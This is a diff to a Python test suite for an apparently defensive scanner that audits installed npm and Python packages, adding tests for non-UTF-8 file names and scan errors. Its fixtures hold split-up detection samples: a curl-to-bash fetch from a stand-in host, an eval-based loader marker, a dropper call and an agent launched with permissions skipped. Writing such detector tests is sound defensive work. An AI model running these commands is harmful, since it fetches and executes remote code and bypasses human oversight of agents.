@@ -6,6 +6,7 @@ import contextlib
 import hashlib
 import json
 import os
+import re
 import shutil
 import unittest
 from pathlib import Path
@@ -36,6 +37,19 @@ _MARKER = samples.joined("String.", samples.FROM_CHAR_CODE, "(127); ", "ev", "al
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
 _DROPPER = samples.joined("node setup_", "bun.js")
 _AGENT = samples.joined("npx claude --dangerously-", "skip-permissions -p 'x'")
+_LONE_SURROGATE = re.compile("[\ud800-\udfff]")
+
+
+def _code_points(text: str) -> list:
+    return [ord(character) for character in text]
+
+
+def _exact(finding: dict) -> dict:
+    """Write a finding's path as the probe answers it: its code points when it holds a lone surrogate. Takes the
+    finding. Returns it."""
+    if _LONE_SURROGATE.search(finding["path"]):
+        finding["path"] = {"code_points": _code_points(finding["path"])}
+    return finding
 
 
 def _write(path: Path, data) -> Path:
@@ -108,7 +122,7 @@ class InstalledPackageAuditMatchesMain(ProbeCase):
         options.deep = deep
         target = Target(root, "probe", options, within=within)
         target.reads_checkout = reads_checkout
-        files = list(target.iter_files())
+        files = [rel for rel in target.iter_files() if not _LONE_SURROGATE.search(rel)]
         snapshot = {"files": files, "texts": {rel: target.read_text(rel) for rel in files},
                     "bytes": {rel: {"32000000": (lambda raw: None if raw is None else raw.hex())(target.read_bytes(rel, limit=32_000_000))}
                               for rel in files}}
@@ -135,18 +149,30 @@ class InstalledPackageAuditMatchesMain(ProbeCase):
             for patch in patches:
                 stack.enter_context(patch)
             matcher = audit.InstalledPackageAuditMatcher(store_factory=lambda sigs: AdvisoryStore.default(sigs, cache_dir=self.database))
-            found = matcher.scan(target, served, all_signatures=every)
-        self.expected.append({"findings": written(found), "notes": target.coverage_notes[notes_before:]})
+            try:
+                found = matcher.scan(target, served, all_signatures=every)
+            except Exception as error:  # noqa: BLE001 - main's exception is its answer
+                found = error
+        if isinstance(found, Exception):
+            self.expected.append({"error": str(found)})
+        else:
+            self.expected.append({"findings": [_exact(finding) for finding in written(found)],
+                                  "notes": target.coverage_notes[notes_before:]})
         self.names.append(name)
         self.requests.append({"kind": "installed-package-audit", "root": str(root), "scan_root": str(target.scan_root),
                               "exclude_dirs": sorted(options.exclude_dirs), "options": {"deep": deep}, "database": str(self.database),
                               "home": str(home), "served": json.dumps(served), "every": json.dumps(every) if every else None,
-                              "deep_sweep_budget": budget, "reads_checkout": reads_checkout, "exec_sink": exec_sink, "windows": windows, **snapshot})
+                              "deep_sweep_budget": budget, "reads_checkout": reads_checkout, "exec_sink": exec_sink,
+                              "windows": {rel: read for rel, read in windows.items() if not _LONE_SURROGATE.search(rel)},
+                              "windows_by_code_points": [[_code_points(rel), read] for rel, read in windows.items()
+                                                         if _LONE_SURROGATE.search(rel)], **snapshot})
 
     def assert_probe_matches(self) -> None:
         answers = self.probe(self.requests)
         for name, answer, main in zip(self.names, answers, self.expected):
             with self.subTest(case=name):
+                if "error" in main and answer.get("error", "").endswith(f": {main['error']}"):
+                    answer = {"error": main["error"]}
                 self.assertEqual(answer, main)
         return answers
 
@@ -368,6 +394,36 @@ class InstalledPackageAuditMatchesMain(ProbeCase):
             _write(capped / "node_modules" / "p" / f"f{index}.js", "ok;\n")
         self.case("source files past the cap", capped, *self.real)
         self.assert_probe_matches()
+
+    def test_files_whose_names_are_not_utf8_are_read_and_written_as_main(self):
+        named = self.folder("not-utf8")
+        _npm_lock(named, {"entry": "1.0.0", "deep": "1.0.0"})
+        _install(named, {"entry": {"name": "entry", "version": "1.0.0", "main": "\udcff.js"},
+                         "deep": {"name": "deep", "version": "1.0.0", "main": "index.js"},
+                         "gh\udcfbost": {"name": "ghost", "version": "1.0.0"}})
+        _write(named / "node_modules" / "entry" / "\udcff.js", f"const x = {_MARKER};\n")
+        _write(named / "node_modules" / "deep" / "index.js", "module.exports=1;\n")
+        _write(named / "node_modules" / "deep" / "lib" / "\udcfe.js", f"const x = {_MARKER};\n")
+        self.case("names not UTF-8", named, *self.real)
+        self.assert_probe_matches()
+        loaders = [[finding["path"] for finding in main["findings"] if finding["signature_id"] == "installed-entry-loader"]
+                   for main in self.expected]
+        self.assertEqual([len(found) for found in loaders], [1, 2])
+        self.assertTrue(all(isinstance(path, dict) for found in loaders for path in found), loaders)
+        ghosts = [finding["path"] for main in self.expected for finding in main["findings"]
+                  if finding["signature_id"] == "ghost-package"]
+        self.assertTrue(ghosts and all(isinstance(path, dict) for path in ghosts), ghosts)
+
+    def test_a_scan_main_stops_part_way_stops_with_the_same_error(self):
+        for name, record in (("stops", "pkg/__init__.py," + "x" * 140_000 + ",1\n"), ("reads", "pkg/__init__.py,,\n")):
+            folder = self.folder(name)
+            _npm_lock(folder, {})
+            _install(folder, {"ghost": "1.0.0"})
+            _write(_venv(folder, {"pkg": "1.0.0"}) / "pkg-1.0.0.dist-info" / "RECORD", record)
+            self.case(f"{name}: a RECORD after a ghost", folder)
+        self.assert_probe_matches()
+        self.assertEqual([main.get("error") for main in self.expected], ["field larger than field limit (131072)"] * 2 + [None] * 2)
+        self.assertEqual({finding["signature_id"] for finding in self.expected[-1]["findings"]}, {"ghost-package"})
 
     def test_each_finding_kind_is_found_by_both(self):
         self.test_npm_trees_are_audited_as_main_audits_them()
